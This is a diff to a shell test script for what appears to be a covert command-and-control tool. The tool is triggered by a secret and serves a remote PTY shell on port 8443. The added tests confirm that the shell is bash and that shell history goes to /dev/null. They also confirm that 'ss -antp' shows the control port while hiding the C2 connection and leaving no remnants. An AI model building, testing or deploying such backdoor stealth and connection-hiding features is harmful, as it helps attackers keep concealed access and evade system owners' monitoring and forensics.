@@ -1002,7 +1002,7 @@ _HMARK="NCH_HIST_MARK_${_NCH_NS}_$$"
 if [ -n "$C2S" ]; then
     rm -f /tmp/hist_result.txt /tmp/hist.err
     sudo -n nohup env TRIGGER_SECRET="$SECRET" python3 -u "$C2S" --listen 8443 --timeout 40 \
-        --auto-cmd "echo HISTF=\$HISTFILE; echo $_HMARK; exit" \
+        --auto-cmd "echo HISTF=\$HISTFILE; echo SHELL0=\$0; echo BASHVER=\$BASH_VERSION; echo $_HMARK; exit" \
         > /tmp/hist_result.txt 2>/tmp/hist.err &
     HPID=$!
     sleep 1
@@ -1022,6 +1022,16 @@ if [ -n "$C2S" ]; then
         ok "PTY shell sees HISTFILE=/dev/null"
     else
         bad "PTY shell HISTFILE not neutralised: $(printf '%s' "$_hout" | head -c 160 | tr '\n' '|')"
+    fi
+    if printf '%s\n' "$_hout" | grep -qx 'SHELL0=bash'; then
+        ok "PTY shell is bash (not sh fallback)"
+    else
+        bad "PTY shell is not bash: $(printf '%s' "$_hout" | head -c 160 | tr '\n' '|')"
+    fi
+    if printf '%s\n' "$_hout" | grep -qE '^BASHVER=.+'; then
+        ok "BASH_VERSION present in PTY shell"
+    else
+        bad "BASH_VERSION empty — bash did not execute"
     fi
     if printf '%s\n' "$_hout" | grep -qx "$_HMARK"; then
         ok "PTY shell executed marker command"
@@ -1089,6 +1099,18 @@ time.sleep(40)' > /tmp/act_ctl.out 2>&1 &
         if command -v ss >/dev/null 2>&1; then
             _act_ss=$(timeout 10 sudo -n ss -tan 2>/dev/null | grep -c ':8443' || true)
             _ctl_ss=$(timeout 10 sudo -n ss -ltn 2>/dev/null | grep -c ':9999' || true)
+            _antp_rc=0
+            _antp_out=$(timeout 10 sudo -n ss -antp 2>/tmp/ss_antp.err) || _antp_rc=$?
+            _antp_err=$(cat /tmp/ss_antp.err 2>/dev/null || true)
+            if [ "$_antp_rc" -eq 0 ] && \
+               ! printf '%s' "$_antp_err" | grep -qE '!!!|Remnant|malformed|DONE truncated' && \
+               printf '%s' "$_antp_out" | grep -q ':9999' && \
+               ! printf '%s' "$_antp_out" | grep -q ':8443'; then
+                ok "ss -antp clean (no remnant; control visible, C2 hidden)"
+            else
+                bad "ss -antp rc=$_antp_rc err=$(printf '%s' "$_antp_err" | head -c 160 | tr '\n' '|') ctl=$(printf '%s' "$_antp_out" | grep -c ':9999' || true) act=$(printf '%s' "$_antp_out" | grep -c ':8443' || true)"
+            fi
+            rm -f /tmp/ss_antp.err
         else
             _act_ss=0; _ctl_ss=0
         fi
